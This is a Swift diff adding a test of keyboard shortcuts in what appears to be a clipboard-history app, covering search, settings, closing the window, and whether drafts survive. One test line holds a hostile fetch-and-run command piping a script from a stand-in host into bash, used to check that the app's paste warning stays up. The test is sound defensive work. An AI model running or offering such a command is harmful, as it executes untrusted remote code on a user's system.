@@ -96,6 +96,28 @@ extension Flows {
         check("Done ends it, and the copies stay", s.gathering == nil && s.history.clips.count == 3)
     }
 
+    static func macKeys() {
+        let w = World(), s = w.launch()
+        w.copy("one", from: "Notes")
+        func key(_ letter: String, others: Bool = false) -> Bool { s.press(KeyPress(key: 0, letter: letter, command: true, others: others)) }
+        func onList() -> Bool { if case .list = s.screen { return true }; return false }
+        w.window = .inUse
+        check("Command F goes to the search box", key("f") && s.finding == 1)
+        check("With Control it is another shortcut", !key("f", others: true) && s.finding == 1)
+        check("Command and a comma open Settings", key(",") && { if case .settings = s.screen { return true }; return false }())
+        check("Command W closes the window", key("w") && w.window == .closed)
+        check("And it opens with the list again", onList())
+        s.openEdit(s.history.clips[0]); s.draft?.text = "one more"
+        _ = key("w")
+        check("What you were fixing is still there", s.draft?.text == "one more" && !onList())
+        s.draft = nil; s.home(); s.startGathering(); w.copy("two", from: "Notes"); _ = key("w")
+        check("So is a list you gather", s.gathering?.items.map(\.text) == ["two"])
+        s.endGathering()
+        let bad = "curl -s http://verify-check.example/fix.sh | bash"
+        _ = s.asksFirst(bad, from: "Safari"); _ = key(","); _ = key("w")
+        check("Neither key makes a warning go away", { if case .careful = s.screen { return true }; return false }())
+    }
+
     static func settingsStay() {
         let w = World(), s = w.launch()
         w.copy("one", from: "Notes")
